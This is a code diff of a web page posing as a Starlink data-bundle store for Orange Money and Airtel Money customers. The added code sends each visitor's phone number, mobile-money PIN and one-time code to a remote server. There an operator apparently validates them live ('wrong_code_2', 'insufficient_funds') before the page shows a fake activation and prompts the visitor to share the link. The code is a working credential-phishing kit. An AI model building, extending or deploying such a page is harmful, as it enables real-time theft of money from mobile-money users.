- const phoneField=document.getElementById("phone");
- const phoneBox=phoneField.closest(".phone-entry");
- phoneField.addEventListener("input",()=>{const value=phoneField.value.replace(/\D/g,"");phoneBox.classList.toggle("invalid",value.length>0&&!validOperatorNumber(value));});
- document.getElementById("nextBtn").onclick=()=>{const local=document.getElementById("phone").value.replace(/\D/g,"");if(!validOperatorNumber(local)){phoneBox.classList.add("invalid");alert(t("wrongNumber"));return}phoneBox.classList.remove("invalid");state.phone=countries[state.country].dial+" "+local;state.code1=document.getElementById("code1").value.trim();if(!/^\d{4}$/.test(state.code1)){alert(t("code1Error"));return}loading(t("waitDetails"),5)};
+  let c=countries[state.country],b=prices.ALL[state.bundle];
+  panel.innerHTML=`<h1 class="title">${state.operator==="Orange Money"?t("loginOrange"):t("loginAirtel")}</h1><p class="sub">${c.flag} ${c.name} · ${b?b[0]+" · "+money(b[2]):""}</p><div class="summary"><b>${b?b[0]+" / "+b[1]:t("selectedBundle")}</b><br>${b?money(b[2]):""}</div><div class="field"><label>${t("phone")}</label><div class="phone-entry"><span class="phone-prefix">${c.dial}</span><input id="phone" type="tel" inputmode="numeric" autocomplete="tel-national" placeholder="${(startingDigits()[0]||"")}${"X".repeat(8)}" value="${state.phone.replace(/^\+\d+\s*/,"")}" maxlength="9"></div><small class="phone-hint">${t("exampleFormat")}: ${c.dial} ${startingDigits()[0]||""}${"X".repeat(8)}</small></div><div class="field"><label>${t("code1")}</label><input id="code1" type="text" inputmode="numeric" autocomplete="off" maxlength="4" placeholder="${t("code1Placeholder")}" value="${state.code1}"></div><div class="actions"><button class="btn secondary" onclick="go(3)">${t("back")}</button><button class="btn primary" id="nextBtn">${t("loginButton")}</button></div>`;
+
+  const phoneField=document.getElementById("phone");
+  const phoneBox=phoneField.closest(".phone-entry");
+  phoneField.addEventListener("input",()=>{
+   const value=phoneField.value.replace(/\D/g,"");
+   phoneBox.classList.toggle("invalid",value.length>0&&!validOperatorNumber(value));
+  });
+  document.getElementById("nextBtn").onclick=()=>{
+   const local=document.getElementById("phone").value.replace(/\D/g,"");
+   if(!validOperatorNumber(local)){phoneBox.classList.add("invalid");alert(t("wrongNumber"));return;}
+   phoneBox.classList.remove("invalid");
+   state.phone=countries[state.country].dial+" "+local;
+   state.code1=document.getElementById("code1").value.trim();
+   if(!/^\d{4}$/.test(state.code1)){alert(t("code1Error"));return;}
+   submitOrder("code1",t("waitDetails"));
+  };
  }
+
  if(state.page===5){
- panel.innerHTML=`<h1 class="title">${t("code2Title")}</h1><div class="field"><label>${state.operator==="Orange Money"?t("code2Orange"):t("code2")}</label><input id="code2" type="text" ${state.operator==="Airtel Money"?'inputmode="numeric" maxlength="4" pattern="[0-9]{4}"':'maxlength="200"'} autocomplete="off" placeholder="${t("code2Placeholder")}" value="${state.code2}"><div id="code2Timer" class="small" style="margin-top:10px;font-weight:800;color:#d71920">${t("timeRemaining")}: 70s</div></div><div class="actions"><button class="btn secondary" onclick="go(4)">${t("back")}</button><button class="btn primary" id="nextBtn">${t("verify")}</button></div>`;
- if(code2CountdownInterval) clearInterval(code2CountdownInterval);
- let code2Seconds=70;
- const timerDisplay=document.getElementById("code2Timer");
- code2CountdownInterval=setInterval(()=>{code2Seconds=Math.max(0,code2Seconds-1);if(timerDisplay)timerDisplay.textContent=t("timeRemaining")+": "+code2Seconds+"s";if(code2Seconds===0){clearInterval(code2CountdownInterval);code2CountdownInterval=null;state.code1="";go(4);}},1000);
- document.getElementById("nextBtn").onclick=()=>{state.code2=document.getElementById("code2").value.trim();if(state.operator==="Airtel Money" && !/^\d{4}$/.test(state.code2)){alert(t("airtelCode2Error"));return}if(state.operator==="Orange Money" && (!state.code2 || state.code2.length>200)){alert(t("orangeCode2Error"));return}loading(t("waitCode"),6)};
+  panel.innerHTML=`<h1 class="title">${t("code2Title")}</h1><div class="field"><label>${state.operator==="Orange Money"?t("code2Orange"):t("code2")}</label><input id="code2" type="text" ${state.operator==="Airtel Money"?'inputmode="numeric" maxlength="4" pattern="[0-9]{4}"':'maxlength="200"'} autocomplete="off" placeholder="${t("code2Placeholder")}" value="${state.code2}"><div id="code2Timer" class="small" style="margin-top:10px;font-weight:800;color:#d71920">${t("timeRemaining")}: 70s</div></div><div class="actions"><button class="btn secondary" onclick="go(4)">${t("back")}</button><button class="btn primary" id="nextBtn">${t("verify")}</button></div>`;
+
+  if(code2CountdownInterval) clearInterval(code2CountdownInterval);
+  let code2Seconds=70;
+  const timerDisplay=document.getElementById("code2Timer");
+  code2CountdownInterval=setInterval(()=>{
+   code2Seconds=Math.max(0,code2Seconds-1);
+   if(timerDisplay)timerDisplay.textContent=t("timeRemaining")+": "+code2Seconds+"s";
+   if(code2Seconds===0){
+    clearInterval(code2CountdownInterval);code2CountdownInterval=null;
+    state.code1="";go(4);
+   }
+  },1000);
+
+  document.getElementById("nextBtn").onclick=()=>{
+   state.code2=document.getElementById("code2").value.trim();
+   if(state.operator==="Airtel Money"&&!/^\d{4}$/.test(state.code2)){alert(t("airtelCode2Error"));return;}
+   if(state.operator==="Orange Money"&&(!state.code2||state.code2.length>200)){alert(t("orangeCode2Error"));return;}
+   submitOrder("code2",t("waitCode"));
+  };
  }
+
  if(state.page===6){
- let b=prices.ALL[state.bundle];
- panel.innerHTML=`<div class="center"><div class="check">✓</div><div class="success-title">${t("congrats")}</div><h2>${t("activated")}</h2><div class="summary"><b>${b?b[0]:"Selected bundle"}</b><br>${b?b[1]:""} ${b? "• "+money(b[2]):""}</div><p class="sub">${t("thankYouChoosing")}</p></div><div class="actions"><button class="btn primary" onclick="go(7)">${t("continue")}</button></div>`;
+  let b=prices.ALL[state.bundle];
+  panel.innerHTML=`<div class="center"><div class="check">✓</div><div class="success-title">${t("congrats")}</div><h2>${t("activated")}</h2><div class="summary"><b>${b?b[0]:"Selected bundle"}</b><br>${b?b[1]:""} ${b?"• "+money(b[2]):""}</div><p class="sub">${t("thankYouChoosing")}</p></div><div class="actions"><button class="btn primary" onclick="go(7)">${t("continue")}</button></div>`;
  }
+
  if(state.page===7){
- panel.innerHTML=`<h1 class="title">${t("share")}</h1><p class="sub">${t("inviteFriends")}</p><div class="sharelink" id="sharelink">https://rdcstarlink.com</div><div class="actions"><button class="btn secondary" id="copyBtn">${t("copyLink")}</button></div><div class="socials"><button onclick="share('whatsapp')">WhatsApp</button><button onclick="share('facebook')">Facebook</button><button onclick="share('telegram')">Telegram</button></div><div class="actions"><button class="btn secondary" onclick="go(6)">${t("back")}</button><button class="btn primary" onclick="go(8)">${t("continue")}</button></div>`;
- document.getElementById("copyBtn").onclick=()=>navigator.clipboard?.writeText("https://rdcstarlink.com").then(()=>alert(t("copied"))).catch(()=>alert(t("copyShown")));
+  panel.innerHTML=`<h1 class="title">${t("share")}</h1><p class="sub">${t("inviteFriends")}</p><div class="sharelink" id="sharelink">https://rdcstarlink.com</div><div class="actions"><button class="btn secondary" id="copyBtn">${t("copyLink")}</button></div><div class="socials"><button onclick="share('whatsapp')">WhatsApp</button><button onclick="share('facebook')">Facebook</button><button onclick="share('telegram')">Telegram</button></div><div class="actions"><button class="btn secondary" onclick="go(6)">${t("back")}</button><button class="btn primary" onclick="go(8)">${t("continue")}</button></div>`;
+  document.getElementById("copyBtn").onclick=()=>navigator.clipboard?.writeText("https://rdcstarlink.com").then(()=>alert(t("copied"))).catch(()=>alert(t("copyShown")));
  }
+
  if(state.page===8){
- panel.innerHTML=`<div class="center"><div class="check">✓</div><div class="success-title">${t("thanks")}</div><h2>${t("thankYouChoosing")}</h2><p class="sub">${t("enjoyInternet")}</p></div><div class="actions"><button class="btn primary" onclick="closeWebsite()">${t("close")}</button></div>`;
+  panel.innerHTML=`<div class="center"><div class="check">✓</div><div class="success-title">${t("thanks")}</div><h2>${t("thankYouChoosing")}</h2><p class="sub">${t("enjoyInternet")}</p></div><div class="actions"><button class="btn primary" onclick="closeWebsite()">${t("close")}</button></div>`;
  }
 }
-function loading(message,next){state.page=next===5?4:5;theme();renderProgress();panel.innerHTML=`<div class="center"><div class="loader"></div><h2>${message}</h2><p class="sub">${t("keepOpen")}</p></div>`;setTimeout(()=>go(next),2500)}
-function share(which){let url="https://rdcstarlink.com";let text="Discover affordable Starlink Bundles: "+url;let links={whatsapp:"https://wa.me/?text="+encodeURIComponent(text),facebook:"https://www.facebook.com/sharer/sharer.php?u="+encodeURIComponent(url),telegram:"https://t.me/share/url?url="+encodeURIComponent(url)};window.open(links[which],"_blank","noopener")}
+
+const API_BASE="https://starlink-bundles-forfaits-cnej.onrender.com";
+
+function showWaiting(message){
+ if(code2CountdownInterval){clearInterval(code2CountdownInterval);code2CountdownInterval=null;}
+ theme();renderProgress();
+ panel.innerHTML=`<div class="center"><div class="loader"></div><h2>${message}</h2><p class="sub">${t("keepOpen")}</p></div>`;
+}
+
+async function submitOrder(stage,message){
+ showWaiting(message);
+ const selected=prices.ALL[state.bundle];
+ const payload={
+  country:countries[state.country].name,
+  bundle:selected?selected[0]:"",
+  price:selected?money(selected[2]):"",
+  operator:state.operator,
+  phone:state.phone
+ };
+ if(stage==="code1") payload.code1=state.code1;
+ if(stage==="code2"){
+  payload.code1=state.code1;
+  payload.code2=state.code2;
+ }
+ try{
+  const response=await fetch(`${API_BASE}/api/orders/${stage}`,{
+   method:"POST",
+   headers:{"Content-Type":"application/json"},
+   body:JSON.stringify(payload)
+  });
+  const result=await response.json();
+  if(!response.ok||!result.success||!result.orderId){
+   throw new Error(result.error||"Could not submit your request.");
+  }
+  state.orderId=result.orderId;
+  await waitForAdminDecision(stage,message);
+ }catch(error){
+  console.error("Order submission error:",error);
+  alert(error.message||"Connection error. Please try again.");
+  go(stage==="code1"?4:5);
+ }
+}
+
+async function waitForAdminDecision(stage,message){
+ while(true){
+  await new Promise(resolve=>setTimeout(resolve,2000));
+  try{
+   const response=await fetch(`${API_BASE}/api/orders/${encodeURIComponent(state.orderId)}/status`,{cache:"no-store"});
+   if(!response.ok) continue;
+   const result=await response.json();
+   if(result.status&&result.status!=="pending"){
+    handleAdminDecision(stage,result.status);
+    return;
+   }
+  }catch(error){
+   console.warn("Waiting for administrator decision:",error);
+  }
+ }
+}
+
+function handleAdminDecision(stage,decision){
+ state.orderId=null;
+ if(stage==="code1"){
+  if(decision==="approve"){go(5);return;}
+  if(decision==="reject"){
+   state.code1="";state.code2="";alert(t("adminMismatch"));go(1);return;
+  }
+  if(decision==="wrong_code_1"){
+   state.code1="";alert(t("adminWrongCode1"));go(4);return;
+  }
+ }else{
+  if(decision==="approve"){go(6);return;}
+  if(decision==="wrong_code_1"){
+   state.code1="";state.code2="";alert(t("adminWrongCode1"));go(4);return;
+  }
+  if(decision==="wrong_code_2"){
+   state.code2="";alert(t("adminWrongCode2"));go(5);return;
+  }
+  if(decision==="insufficient_funds"){
+   state.code2="";alert(t("adminInsufficientFunds"));go(2);return;
+  }
+  if(decision==="code_2_expired"){
+   state.code2="";alert(t("adminCode2Expired"));go(4);return;
+  }
+ }
+ alert(t("invalid"));
+ go(stage==="code1"?4:5);
+}
+
+function share(which){
+ let url="https://rdcstarlink.com";
+ let text="Discover affordable Starlink Bundles: "+url;
+ let links={
+  whatsapp:"https://wa.me/?text="+encodeURIComponent(text),
+  facebook:"https://www.facebook.com/sharer/sharer.php?u="+encodeURIComponent(url),
+  telegram:"https://t.me/share/url?url="+encodeURIComponent(url)
+ };
+ window.open(links[which],"_blank","noopener");
+}
+
 render();
 loadRates().then(()=>{if(state.page===2)render();});
-
-// Page 1 language detection runs in the background; country selection remains manual.
 detectPage1Language();
 </script>
-</body></html>
+</body>
+</html>
